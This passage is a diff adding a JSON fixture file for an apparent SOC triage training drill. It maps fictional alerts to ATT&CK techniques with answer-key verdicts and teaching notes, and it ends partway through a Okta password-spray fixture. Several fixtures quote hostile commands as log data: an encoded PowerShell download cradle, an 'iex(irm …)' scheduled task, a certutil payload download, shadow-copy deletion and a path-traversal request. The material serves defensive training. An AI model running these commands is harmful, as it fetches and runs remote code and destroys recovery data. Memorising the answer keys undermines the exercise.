@@ -1,0 +1,2809 @@
+{
+ "source": "Garrison triage drill",
+ "attack_version": "20.1",
+ "attack": {
+  "T1003.001": "OS Credential Dumping: LSASS Memory",
+  "T1003.002": "OS Credential Dumping: Security Account Manager",
+  "T1003.003": "OS Credential Dumping: NTDS",
+  "T1003.006": "OS Credential Dumping: DCSync",
+  "T1008": "Fallback Channels",
+  "T1012": "Query Registry",
+  "T1018": "Remote System Discovery",
+  "T1020": "Automated Exfiltration",
+  "T1021.001": "Remote Services: Remote Desktop Protocol",
+  "T1021.002": "Remote Services: SMB/Windows Admin Shares",
+  "T1021.004": "Remote Services: SSH",
+  "T1027": "Obfuscated Files or Information",
+  "T1027.006": "Obfuscated Files or Information: HTML Smuggling",
+  "T1027.013": "Obfuscated Files or Information: Encrypted/Encoded File",
+  "T1030": "Data Transfer Size Limits",
+  "T1036.001": "Masquerading: Invalid Code Signature",
+  "T1036.005": "Masquerading: Match Legitimate Resource Name or Location",
+  "T1036.007": "Masquerading: Double File Extension",
+  "T1040": "Network Sniffing",
+  "T1041": "Exfiltration Over C2 Channel",
+  "T1046": "Network Service Discovery",
+  "T1047": "Windows Management Instrumentation",
+  "T1048.003": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol",
+  "T1053.003": "Scheduled Task/Job: Cron",
+  "T1053.005": "Scheduled Task/Job: Scheduled Task",
+  "T1055": "Process Injection",
+  "T1059": "Command and Scripting Interpreter",
+  "T1059.001": "Command and Scripting Interpreter: PowerShell",
+  "T1059.004": "Command and Scripting Interpreter: Unix Shell",
+  "T1059.005": "Command and Scripting Interpreter: Visual Basic",
+  "T1069.002": "Permission Groups Discovery: Domain Groups",
+  "T1071.001": "Application Layer Protocol: Web Protocols",
+  "T1071.002": "Application Layer Protocol: File Transfer Protocols",
+  "T1071.004": "Application Layer Protocol: DNS",
+  "T1078.001": "Valid Accounts: Default Accounts",
+  "T1078.002": "Valid Accounts: Domain Accounts",
+  "T1078.003": "Valid Accounts: Local Accounts",
+  "T1078.004": "Valid Accounts: Cloud Accounts",
+  "T1087.002": "Account Discovery: Domain Account",
+  "T1090.002": "Proxy: External Proxy",
+  "T1090.003": "Proxy: Multi-hop Proxy",
+  "T1095": "Non-Application Layer Protocol",
+  "T1098": "Account Manipulation",
+  "T1098.001": "Account Manipulation: Additional Cloud Credentials",
+  "T1098.002": "Account Manipulation: Additional Email Delegate Permissions",
+  "T1098.003": "Account Manipulation: Additional Cloud Roles",
+  "T1098.004": "Account Manipulation: SSH Authorized Keys",
+  "T1098.005": "Account Manipulation: Device Registration",
+  "T1098.007": "Account Manipulation: Additional Local or Domain Groups",
+  "T1102": "Web Service",
+  "T1105": "Ingress Tool Transfer",
+  "T1110.001": "Brute Force: Password Guessing",
+  "T1110.003": "Brute Force: Password Spraying",
+  "T1110.004": "Brute Force: Credential Stuffing",
+  "T1111": "Multi-Factor Authentication Interception",
+  "T1112": "Modify Registry",
+  "T1114.003": "Email Collection: Email Forwarding Rule",
+  "T1133": "External Remote Services",
+  "T1134.001": "Access Token Manipulation: Token Impersonation/Theft",
+  "T1135": "Network Share Discovery",
+  "T1136.001": "Create Account: Local Account",
+  "T1136.002": "Create Account: Domain Account",
+  "T1136.003": "Create Account: Cloud Account",
+  "T1140": "Deobfuscate/Decode Files or Information",
+  "T1176.001": "Software Extensions: Browser Extensions",
+  "T1189": "Drive-by Compromise",
+  "T1190": "Exploit Public-Facing Application",
+  "T1197": "BITS Jobs",
+  "T1203": "Exploitation for Client Execution",
+  "T1204.001": "User Execution: Malicious Link",
+  "T1204.002": "User Execution: Malicious File",
+  "T1204.003": "User Execution: Malicious Image",
+  "T1207": "Rogue Domain Controller",
+  "T1210": "Exploitation of Remote Services",
+  "T1218": "System Binary Proxy Execution",
+  "T1218.005": "System Binary Proxy Execution: Mshta",
+  "T1218.010": "System Binary Proxy Execution: Regsvr32",
+  "T1218.011": "System Binary Proxy Execution: Rundll32",
+  "T1219": "Remote Access Tools",
+  "T1219.002": "Remote Access Tools: Remote Desktop Software",
+  "T1482": "Domain Trust Discovery",
+  "T1484.001": "Domain or Tenant Policy Modification: Group Policy Modification",
+  "T1484.002": "Domain or Tenant Policy Modification: Trust Modification",
+  "T1485": "Data Destruction",
+  "T1486": "Data Encrypted for Impact",
+  "T1490": "Inhibit System Recovery",
+  "T1491.001": "Defacement: Internal Defacement",
+  "T1496.001": "Resource Hijacking: Compute Hijacking",
+  "T1505.003": "Server Software Component: Web Shell",
+  "T1528": "Steal Application Access Token",
+  "T1530": "Data from Cloud Storage",
+  "T1531": "Account Access Removal",
+  "T1534": "Internal Spearphishing",
+  "T1535": "Unused/Unsupported Cloud Regions",
+  "T1537": "Transfer Data to Cloud Account",
+  "T1539": "Steal Web Session Cookie",
+  "T1543.001": "Create or Modify System Process: Launch Agent",
+  "T1543.002": "Create or Modify System Process: Systemd Service",
+  "T1543.003": "Create or Modify System Process: Windows Service",
+  "T1543.004": "Create or Modify System Process: Launch Daemon",
+  "T1546.003": "Event Triggered Execution: Windows Management Instrumentation Event Subscription",
+  "T1547.001": "Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder",
+  "T1548.002": "Abuse Elevation Control Mechanism: Bypass User Account Control",
+  "T1548.003": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+  "T1550.001": "Use Alternate Authentication Material: Application Access Token",
+  "T1550.002": "Use Alternate Authentication Material: Pass the Hash",
+  "T1550.003": "Use Alternate Authentication Material: Pass the Ticket",
+  "T1550.004": "Use Alternate Authentication Material: Web Session Cookie",
+  "T1552.001": "Unsecured Credentials: Credentials In Files",
+  "T1552.002": "Unsecured Credentials: Credentials in Registry",
+  "T1553.005": "Subvert Trust Controls: Mark-of-the-Web Bypass",
+  "T1555": "Credentials from Password Stores",
+  "T1555.003": "Credentials from Password Stores: Credentials from Web Browsers",
+  "T1556.006": "Modify Authentication Process: Multi-Factor Authentication",
+  "T1556.007": "Modify Authentication Process: Hybrid Identity",
+  "T1558.001": "Steal or Forge Kerberos Tickets: Golden Ticket",
+  "T1558.002": "Steal or Forge Kerberos Tickets: Silver Ticket",
+  "T1558.003": "Steal or Forge Kerberos Tickets: Kerberoasting",
+  "T1558.004": "Steal or Forge Kerberos Tickets: AS-REP Roasting",
+  "T1560.001": "Archive Collected Data: Archive via Utility",
+  "T1563.002": "Remote Service Session Hijacking: RDP Hijacking",
+  "T1564.012": "Hide Artifacts: File/Path Exclusions",
+  "T1566.001": "Phishing: Spearphishing Attachment",
+  "T1566.002": "Phishing: Spearphishing Link",
+  "T1566.003": "Phishing: Spearphishing via Service",
+  "T1567.002": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+  "T1568.002": "Dynamic Resolution: Domain Generation Algorithms",
+  "T1569.002": "System Services: Service Execution",
+  "T1571": "Non-Standard Port",
+  "T1572": "Protocol Tunneling",
+  "T1573.002": "Encrypted Channel: Asymmetric Cryptography",
+  "T1574.001": "Hijack Execution Flow: DLL",
+  "T1574.008": "Hijack Execution Flow: Path Interception by Search Order Hijacking",
+  "T1578.002": "Modify Cloud Compute Infrastructure: Create Cloud Instance",
+  "T1583.001": "Acquire Infrastructure: Domains",
+  "T1586.002": "Compromise Accounts: Email Accounts",
+  "T1606.002": "Forge Web Credentials: SAML Tokens",
+  "T1609": "Container Administration Command",
+  "T1610": "Deploy Container",
+  "T1611": "Escape to Host",
+  "T1613": "Container and Resource Discovery",
+  "T1619": "Cloud Storage Object Discovery",
+  "T1621": "Multi-Factor Authentication Request Generation",
+  "T1684.001": "Social Engineering: Impersonation",
+  "T1684.002": "Social Engineering: Email Spoofing",
+  "T1685": "Disable or Modify Tools",
+  "T1685.001": "Disable or Modify Tools: Disable or Modify Windows Event Log",
+  "T1685.002": "Disable or Modify Tools: Disable or Modify Cloud Log",
+  "T1685.005": "Disable or Modify Tools: Clear Windows Event Logs",
+  "T1686.001": "Disable or Modify System Firewall: Cloud Firewall",
+  "T1686.003": "Disable or Modify System Firewall: Windows Host Firewall"
+ },
+ "fixtures": [
+  {
+   "id": "gar-01",
+   "title": "Office application spawned encoded PowerShell",
+   "source": "Sysmon · Event ID 1 (Process Create)",
+   "category": "endpoint",
+   "time": "2026-09-15 08:41:07",
+   "fields": {
+    "Computer": "DEN-LT-1041.kestrel.local",
+    "User": "KESTREL\\jmorales",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "ParentCommandLine": "\"WINWORD.EXE\" /n \"C:\\Users\\jmorales\\Downloads\\Remittance_0915.docm\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA4ADAALwBhAC4AcABzADEAJwApAA==",
+    "IntegrityLevel": "Medium"
+   },
+   "context": [
+    "Sysmon Event ID 3 two seconds later: powershell.exe → 203.0.113.80:80"
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1059.001",
+   "also_techniques": [],
+   "summary": "Office → PowerShell with an encoded download cradle is the classic macro dropper. The detection fires on PowerShell execution, so T1059.001 is the technique; the phishing email that delivered it would be T1566.001. Always decode -enc blobs: they are Base64 of UTF-16LE text."
+  },
+  {
+   "id": "gar-02",
+   "title": "Unsigned process opened a handle to LSASS",
+   "source": "Sysmon · Event ID 10 (Process Access)",
+   "category": "endpoint",
+   "time": "2026-09-15 02:17:44",
+   "fields": {
+    "Computer": "DEN-LT-1060.kestrel.local",
+    "SourceImage": "C:\\Users\\Public\\svch0st.exe",
+    "SourceUser": "KESTREL\\ewright",
+    "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+    "GrantedAccess": "0x1010",
+    "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d1e4|C:\\Windows\\System32\\KERNELBASE.dll+2c13e|UNKNOWN(00007FF6A1B21F33)",
+    "Signed": "false"
+   },
+   "context": [
+    "File first seen on host 01:58. Hash not found in internal allowlist."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1003.001",
+   "also_techniques": [],
+   "summary": "Reading LSASS memory is how attackers harvest NTLM hashes and Kerberos tickets. The masquerading name is a supporting clue (T1036.005), but the behaviour the alert caught is the LSASS read: T1003.001. Credential theft on a live host is critical because it precedes lateral movement."
+  },
+  {
+   "id": "gar-03",
+   "title": "Volume shadow copies deleted",
+   "source": "Halberd EDR · Behavioural detection",
+   "category": "endpoint",
+   "time": "2026-09-15 03:02:19",
+   "fields": {
+    "host": "DEN-FS01",
+    "user": "KESTREL\\svc_backup",
+    "process": "C:\\Windows\\System32\\vssadmin.exe",
+    "command_line": "vssadmin.exe delete shadows /all /quiet",
+    "parent": "C:\\Windows\\System32\\cmd.exe /c C:\\ProgramData\\upd\\update.exe -run",
+    "grandparent": "C:\\ProgramData\\upd\\update.exe",
+    "also_seen": "wmic.exe shadowcopy delete; bcdedit /set {default} recoveryenabled No"
+   },
+   "context": [
+    "Change calendar: no maintenance scheduled for DEN-FS01 this week.",
+    "DEN-BKP01 nightly job for DEN-FS01 completed 01:00 using its own snapshots, not VSS deletion."
+   ],
+   "verdict": "true_positive",
+   "severity": "critical",
+   "technique": "T1490",
+   "also_techniques": [],
+   "summary": "T1490 Inhibit System Recovery is the step before T1486 (encryption). Catching it here can be the difference between a contained incident and a company-wide outage. Note that a privileged service account doing it is a reason for more alarm, not less."
+  },
+  {
+   "id": "gar-04",
+   "title": "Scheduled task created to run hidden PowerShell",
+   "source": "Windows Security · Event ID 4698",
+   "category": "endpoint",
+   "time": "2026-09-15 10:22:51",
+   "fields": {
+    "Computer": "DEN-LT-1050.kestrel.local",
+    "SubjectUserName": "sturner",
+    "TaskName": "\\Microsoft\\Windows\\SyncCheck",
+    "Triggers": "LogonTrigger (any user); TimeTrigger repeat PT15M",
+    "RunLevel": "HighestAvailable",
+    "Command": "powershell.exe",
+    "Arguments": "-w hidden -c \"iex(irm https://cdn-sync.example.net/s)\""
+   },
+   "context": [
+    "sturner is an HR Business Partner, not in IT-Admins.",
+    "Microsoft does not ship a task called SyncCheck."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1053.005",
+   "also_techniques": [],
+   "summary": "Scheduled tasks are one of the most common persistence methods because they survive reboots and can run with high privilege. The technique is T1053.005; the PowerShell it runs is a second technique (T1059.001) you would add in the case notes."
+  },
+  {
+   "id": "gar-05",
+   "title": "PsExec service installed on file server",
+   "source": "Windows System · Event ID 7045",
+   "category": "endpoint",
+   "time": "2026-09-15 19:06:12",
+   "fields": {
+    "Computer": "DEN-FS01.kestrel.local",
+    "ServiceName": "PSEXESVC",
+    "ImagePath": "%SystemRoot%\\PSEXESVC.exe",
+    "ServiceType": "user mode service",
+    "StartType": "demand start",
+    "AccountName": "LocalSystem",
+    "Related 4624": "Logon Type 3 · KESTREL\\mreyes from 10.10.20.121 (DEN-LT-1021)"
+   },
+   "context": [
+    "Change CHG-2318 (approved): \"Patch FS01 SMB stack, 19:00–21:00, owner M. Reyes\".",
+    "mreyes is a Systems Administrator in Server Admins."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1569.002",
+   "also_techniques": [],
+   "summary": "The rule worked: PsExec really did install a service and run commands remotely, which is how attackers move laterally too. What makes it benign is authorization, which you prove with the change ticket, not with a feeling that the admin is trustworthy. The technique is T1569.002 Service Execution."
+  },
+  {
+   "id": "gar-06",
+   "title": "Possible credential dumping: ProcDump full memory dump",
+   "source": "Halberd EDR · Custom IOA \"procdump -ma\"",
+   "category": "endpoint",
+   "time": "2026-09-15 14:35:20",
+   "fields": {
+    "host": "DEN-APP01",
+    "user": "KESTREL\\mreyes",
+    "process": "C:\\Tools\\Sysinternals\\procdump64.exe",
+    "command_line": "procdump64.exe -ma 4128 D:\\dumps\\w3wp_erp_hang.dmp",
+    "target_pid": "4128 (w3wp.exe, AppPool \"KestrelERP\")",
+    "rule_logic": "process_name = procdump* AND command_line CONTAINS \"-ma\""
+   },
+   "context": [
+    "Ticket INC-77120: \"ERP hangs at month-end close, vendor asked for a w3wp memory dump\" (assigned to mreyes)."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1003.001",
+   "also_techniques": [],
+   "summary": "The rule is meant to catch LSASS dumping (T1003.001), but this run never touched LSASS, so the behaviour the rule hunts for did not happen: false positive, not benign true positive. Reading the target of the action rather than just the tool name is the core skill here."
+  },
+  {
+   "id": "gar-07",
+   "title": "Run key added by script from Downloads",
+   "source": "Sysmon · Event ID 13 (Registry value set)",
+   "category": "endpoint",
+   "time": "2026-09-15 11:48:03",
+   "fields": {
+    "Computer": "DEN-LT-1070.kestrel.local",
+    "User": "KESTREL\\jwebb",
+    "Image": "C:\\Windows\\System32\\wscript.exe",
+    "ProcessCommandLine": "wscript.exe \"C:\\Users\\jwebb\\Downloads\\Invoice_8812.pdf.js\"",
+    "TargetObject": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveUpdate",
+    "Details": "C:\\Users\\jwebb\\AppData\\Roaming\\odu\\odupd.exe"
+   },
+   "context": [
+    "odupd.exe: unsigned, first seen on this host 11:47."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1547.001",
+   "also_techniques": [],
+   "summary": "Run keys launch a program every time the user logs on: textbook persistence, T1547.001. The double extension is T1036.007 and the user opening it is T1204.002, both worth noting, but the event that fired is the registry write."
+  },
+  {
+   "id": "gar-08",
+   "title": "PowerShell download cradle on workstation",
+   "source": "Halberd EDR · \"PowerShell Net.WebClient download\"",
+   "category": "endpoint",
+   "time": "2026-09-15 06:10:33",
+   "fields": {
+    "host": "DEN-WS-2011",
+    "user": "NT AUTHORITY\\SYSTEM",
+    "parent": "C:\\Windows\\CCM\\CcmExec.exe",
+    "command_line": "powershell.exe -ExecutionPolicy AllSigned -File C:\\Windows\\ccmcache\\4f\\Install-CADPlugin.ps1",
+    "script_block": "(New-Object Net.WebClient).DownloadFile('https://swrepo.kestrel.local/cad/plugin-2.4.msi', $msi)",
+    "script_signer": "CN=Kestrel Dynamics IT Code Signing"
+   },
+   "context": [
+    "Software deployment \"SOLIDWORKS plugin 2.4\" targeted at the CAD Users collection, 06:00 window.",
+    "obennett (DEN-WS-2011) is in CAD Users."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1059.001",
+   "also_techniques": [],
+   "summary": "Compare with the Office macro alert: same technique (T1059.001) and the same \"download cradle\" pattern, opposite answer. Context decides it: parent process, signer, destination and change schedule. Detection rules see behaviour; analysts supply intent."
+  },
+  {
+   "id": "gar-09",
+   "title": "Certutil used to download an executable",
+   "source": "Sysmon · Event ID 1 (Process Create)",
+   "category": "endpoint",
+   "time": "2026-09-15 13:15:40",
+   "fields": {
+    "Computer": "WIC-WS-3002.kestrel.local",
+    "User": "KESTREL\\mjohnson",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "ParentCommandLine": "cmd.exe /c \"C:\\Users\\mjohnson\\AppData\\Local\\Temp\\x7.bat\"",
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.17/p.txt C:\\ProgramData\\p.exe"
+   },
+   "context": [
+    "Sysmon Event ID 11: C:\\ProgramData\\p.exe created (MZ header, unsigned)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1105",
+   "also_techniques": [],
+   "summary": "Bringing attacker tools onto a host is T1105 Ingress Tool Transfer. If the command had been certutil -decode on a Base64 blob already on disk, that would be T1140 instead, so read the switches."
+  },
+  {
+   "id": "gar-10",
+   "title": "Security event log cleared on ERP server",
+   "source": "Windows Security · Event ID 1102",
+   "category": "endpoint",
+   "time": "2026-09-15 02:44:09",
+   "fields": {
+    "Computer": "DEN-APP01.kestrel.local",
+    "EventID": "1102 — The audit log was cleared",
+    "SubjectUserName": "svc_backup",
+    "SubjectLogonId": "0x3E8A21F",
+    "Preceding 4624": "Logon Type 10 (RemoteInteractive) · svc_backup from 10.10.20.42 at 02:31"
+   },
+   "context": [
+    "svc_backup is a non-interactive service account; it has never had an RDP logon in 90 days of history.",
+    "10.10.20.42 is DEN-LT-1042, Bhavik Patel's laptop (Senior Accountant)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1685.005",
+   "also_techniques": [],
+   "summary": "Clearing logs is anti-forensics: T1685.005 in current ATT&CK. Older versions, and a lot of SIEM content you will meet on the job, still call it T1070.001. Turning logging off so new events are never written would be T1685.001. Event 1102 itself is almost never benign outside a documented rebuild, and it is a strong signal that something worse happened just before it."
+  },
+  {
+   "id": "gar-11",
+   "title": "Possible DNS tunnelling: high-volume TXT queries",
+   "source": "DNS analytics · Long-subdomain / TXT volume",
+   "category": "network",
+   "time": "2026-09-15 15:30:00",
+   "fields": {
+    "src_host": "DEN-WS-2010 (10.10.21.10)",
+    "window": "30 min",
+    "query_type": "TXT (4,812 queries)",
+    "unique_subdomains": "4,790",
+    "avg_label_length": "52 chars",
+    "sample_query": "nbswy3dpeb3w64tmmqqgk3dmn5xgk3tf.t1.data-sync.example.net",
+    "resolver": "10.10.10.5 (DEN-DC01) → forwarded to authoritative NS for data-sync.example.net"
+   },
+   "context": [
+    "data-sync.example.net registered 6 days ago.",
+    "No other Kestrel host queries this domain."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1071.004",
+   "also_techniques": [],
+   "summary": "DNS tunnelling hides C2 or data in DNS queries, which often slip through firewalls because every host must resolve names. That is T1071.004. A DGA (T1568.002) is different: many random domain names looked up to find a C2 server, not many subdomains of one domain carrying data."
+  },
+  {
+   "id": "gar-12",
+   "title": "High-entropy domain names resolved by many hosts",
+   "source": "DNS analytics · Possible DGA",
+   "category": "network",
+   "time": "2026-09-15 09:05:00",
+   "fields": {
+    "src_hosts": "214 distinct internal hosts",
+    "window": "1 h",
+    "sample_queries": "img-7f3a9c2e1b.cdn.example.com, img-0d94be71aa.cdn.example.com, js-c41f08d2e9.cdn.example.com",
+    "rcode": "NOERROR (100%)",
+    "parent_domain_age": "9 years",
+    "requesting_process": "chrome.exe, msedge.exe"
+   },
+   "context": [
+    "cdn.example.com is the content network behind the Kestrel intranet and the WorkSuite portal (asset owner: Web team)."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1568.002",
+   "also_techniques": [],
+   "summary": "Entropy-based DGA detections are noisy because CDNs and cloud services generate random-looking hostnames. Check the parent domain's age, the response codes and how many hosts are involved before you call it."
+  },
+  {
+   "id": "gar-13",
+   "title": "Internal SYN scan across user subnets",
+   "source": "Suricata IDS · ET SCAN Potential SSH/RDP/SMB scan",
+   "category": "network",
+   "time": "2026-09-15 01:12:30",
+   "fields": {
+    "src_ip": "10.10.10.70",
+    "dest": "10.10.20.0/24, 10.10.21.0/24, 10.20.10.0/24",
+    "dest_ports": "1–1024, 3389, 5985, 8080",
+    "flags": "SYN only",
+    "rate": "~2,300 packets/sec for 41 min",
+    "http_probes": "Nessus plugin markers in HTTP requests"
+   },
+   "context": [
+    "10.10.10.70 = scanner appliance, service account svc_scanner (Security team).",
+    "Change CHG-2291: weekly authenticated vulnerability scan, Tuesdays 01:00–03:00."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1046",
+   "also_techniques": [],
+   "summary": "Internal port scanning is T1046 Network Service Discovery. Scanning from outside before an attack (T1595) is reconnaissance, a different tactic. The same alert from a user laptop would be a serious true positive, so always check what the source asset is."
+  },
+  {
+   "id": "gar-14",
+   "title": "Path traversal exploit attempt against public web server",
+   "source": "Suricata IDS · ET EXPLOIT Apache HTTP Server Path Traversal (CVE-2021-41773)",
+   "category": "network",
+   "time": "2026-09-15 04:51:02",
+   "fields": {
+    "src_ip": "192.0.2.211",
+    "dest": "DEN-WEB01 (DMZ) :443",
+    "http_request": "GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd HTTP/1.1",
+    "http_status": "404",
+    "response_bytes": "162",
+    "server_header": "nginx",
+    "other_requests_same_src": "312 requests in 6 min to /wp-login.php, /.env, /phpmyadmin/, /cgi-bin/…"
+   },
+   "context": [
+    "DEN-WEB01 runs nginx; Apache is not installed.",
+    "192.0.2.211 appears on a commodity scanner blocklist."
+   ],
+   "verdict": "true_positive",
+   "severity": "low",
+   "technique": "T1190",
+   "also_techniques": [],
+   "summary": "A failed attack is still an attack: verdict true positive. Severity is low because there was no impact and the target is not vulnerable. Calling this a false positive is a common beginner mistake: FP means the detection was wrong, not that the attacker failed."
+  },
+  {
+   "id": "gar-15",
+   "title": "Large upload to personal cloud storage",
+   "source": "Web proxy · DLP volume threshold",
+   "category": "network",
+   "time": "2026-09-15 22:47:15",
+   "fields": {
+    "user": "nfoster",
+    "src_host": "DEN-WS-2010 (10.10.21.10)",
+    "url": "https://upload.files-share.example.org/v2/upload",
+    "category": "Personal Storage",
+    "method": "POST",
+    "bytes_out": "4.2 GB over 38 min",
+    "user_agent": "rclone/v1.66.0",
+    "source_path_hint": "\\\\DEN-FS01\\Engineering\\Programs\\"
+   },
+   "context": [
+    "HR flag: nfoster resigned, last working day 2026-09-18.",
+    "Personal storage uploads are blocked by policy; this one went through an uncategorized subdomain."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1567.002",
+   "also_techniques": [],
+   "summary": "Exfiltration to a cloud storage service is T1567.002. T1537 is moving data between cloud accounts inside a cloud provider, which this is not. Insider cases need HR and Legal involved before anyone speaks to the employee."
+  },
+  {
+   "id": "gar-16",
+   "title": "Periodic beaconing to rare external IP",
+   "source": "Network analytics · Beacon detection",
+   "category": "network",
+   "time": "2026-09-15 07:00:00",
+   "fields": {
+    "src_host": "DEN-LT-1051 (10.10.20.51)",
+    "dest": "192.0.2.66:443",
+    "tls_sni": "update.example.org",
+    "tls_cert": "self-signed, CN=update.example.org, issued 3 days ago",
+    "interval": "60 s ± 2 s jitter, 18 h",
+    "connections": "1,083",
+    "bytes_per_session": "~540 out / ~220 in",
+    "prevalence": "1 of 1,140 Kestrel hosts"
+   },
+   "context": [
+    "DEN-LT-1051 belongs to dkim (Recruiter)."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1071.001",
+   "also_techniques": [],
+   "summary": "C2 over HTTPS is T1071.001 Web Protocols. It uses the normal port, so T1571 does not apply, and it talks to an attacker server, not a legitimate service like a cloud drive (T1102). Beaconing is caught by its rhythm and rarity, not by content."
+  },
+  {
+   "id": "gar-17",
+   "title": "SQL injection pattern in intranet search request",
+   "source": "Suricata IDS · ET WEB_SERVER Possible SQL Injection SELECT FROM",
+   "category": "network",
+   "time": "2026-09-15 10:03:27",
+   "fields": {
+    "src_ip": "10.10.20.124 (DEN-LT-1024)",
+    "dest": "kb.kestrel.local (10.10.10.45):443",
+    "http_request": "GET /search?q=select+from+where+example+splunk+query HTTP/1.1",
+    "http_status": "200",
+    "response_bytes": "18,442 (normal search results page)",
+    "user": "agrant"
+   },
+   "context": [
+    "agrant is a Security Analyst; kb.kestrel.local is the internal knowledge base."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1190",
+   "also_techniques": [],
+   "summary": "Keyword signatures match text, not intent. The behaviour the rule wants (exploiting the app, T1190) did not happen, so this is a false positive. Compare with the path traversal alert, which was a real but failed attack."
+  },
+  {
+   "id": "gar-18",
+   "title": "Credential phishing campaign, clicks observed",
+   "source": "Email gateway · Phish URL detection (post-delivery)",
+   "category": "email",
+   "time": "2026-09-15 08:12:00",
+   "fields": {
+    "from": "\"WorkSuite Security\" <no-reply@worksuite-login.example.net>",
+    "reply_to": "helpdesk@mailbox.example.net",
+    "subject": "Action required: your password expires today",
+    "recipients": "37 (Finance, Sales, HR)",
+    "url": "https://worksuite-login.example.net/auth?u=<recipient>",
+    "auth_results": "spf=pass (example.net) dkim=none dmarc=none",
+    "delivered": "37 / 37"
+   },
+   "context": [
+    "Proxy: 3 users visited the URL (bpatel, cflores, dkim); 1 POST to /auth from cflores.",
+    "Real WorkSuite sign-in is login.worksuite-mail.net."
+   ],
+   "verdict": "true_positive",
+   "severity": "high",
+   "technique": "T1566.002",
+   "also_techniques": [],
+   "summary": "A link to a credential-harvesting page is T1566.002. Some teams map credential harvesting to T1598.003 (phishing for information) instead; either is defensible in a write-up. Severity is high, not medium, because a credential was likely submitted."
+  },
+  {
+   "id": "gar-19",
+   "title": "Password-protected archive containing a shortcut file",
+   "source": "Email gateway · Sandbox verdict: malicious",
+   "category": "email",
+   "time": "2026-09-15 11:27:40",
+   "fields": {
+    "from": "accounting@vendor-billing.example.org (first-time sender)",
+    "to": "jmorales@kestreldynamics.com",
+    "subject": "RE: overdue invoice 44812",
+    "attachment": "Invoice_44812.zip (password in body: \"4481\")",
+    "archive_contents": "Invoice_44812.pdf.lnk",
+    "sandbox": "lnk → cmd /c powershell -w hidden …; contacts 203.0.113.140",
+    "delivery": "Delivered to inbox (encrypted archive bypassed inline scan)"
+   },
+   "context": [
+    "EDR: no execution of the .lnk on DEN-LT-1041 so far."
+   ],
+   "verdict": "true_positive",
+   "severity": "medium",
+   "technique": "T1566.001",
+   "also_techniques": [],
+   "summary": "The detection is the malicious attachment, T1566.001. T1204.002 (User Execution) only applies once someone opens it, and the EDR shows nobody has. That is also why severity is medium rather than high: delivered but not executed."
+  },
+  {
+   "id": "gar-20",
+   "title": "Phishing link detected: payroll login lure",
+   "source": "Email gateway · Credential phish heuristic",
+   "category": "email",
+   "time": "2026-09-15 13:00:05",
+   "fields": {
+    "from": "\"Kestrel Payroll\" <payroll-notice@phish-sim.example.com>",
+    "recipients": "180 (All Staff, batch 2 of 4)",
+    "subject": "Your September pay statement is ready",
+    "url": "https://phish-sim.example.com/l/9c1e2?t=<token>",
+    "header": "X-Awareness-Campaign: KD-Q3-2026",
+    "sending_ip": "198.51.100.73"
+   },
+   "context": [
+    "Security-awareness calendar: \"Q3 phishing simulation, 15–17 Sep\" (owner: Aisha Grant).",
+    "198.51.100.73 is in the allowlisted range of the awareness-training vendor."
+   ],
+   "verdict": "benign_true_positive",
+   "severity": "informational",
+   "technique": "T1566.002",
+   "also_techniques": [],
+   "summary": "The gateway correctly spotted a phish, so the detection was right, and the activity is authorized. Verify it with the campaign owner rather than trusting the header alone, because attackers can copy headers too."
+  },
+  {
+   "id": "gar-21",
+   "title": "User-reported phishing: password reset email",
+   "source": "Phish report button · User submission",
+   "category": "email",
+   "time": "2026-09-15 16:20:11",
+   "fields": {
+    "reported_by": "hsato",
+    "from": "\"Kestrel HR\" <hr-noreply@kestreldynamics.com>",
+    "subject": "Reset your PayStream password",
+    "url": "https://kestrel.paystream.example.com/reset?token=<one-time>",
+    "auth_results": "spf=pass dkim=pass (kestreldynamics.com) dmarc=pass",
+    "received": "16:18:02"
+   },
+   "context": [
+    "PayStream portal audit log: password reset requested for hsato at 16:17:55 from the account's usual IP.",
+    "kestrel.paystream.example.com is the sanctioned payroll SaaS on the allowlist."
+   ],
+   "verdict": "false_positive",
+   "severity": "informational",
+   "technique": "T1566.002",
+   "also_techniques": [],
+   "summary": "User reports are a detection source like any other, and many are false positives. Treat them with respect: a quick, friendly \"this one is safe\" keeps people reporting the ones that are not."
+  },
+  {
+   "id": "gar-22",
+   "title": "Password spray against Okta from one IP",
+   "source": "Okta System Log · Many users, one source",
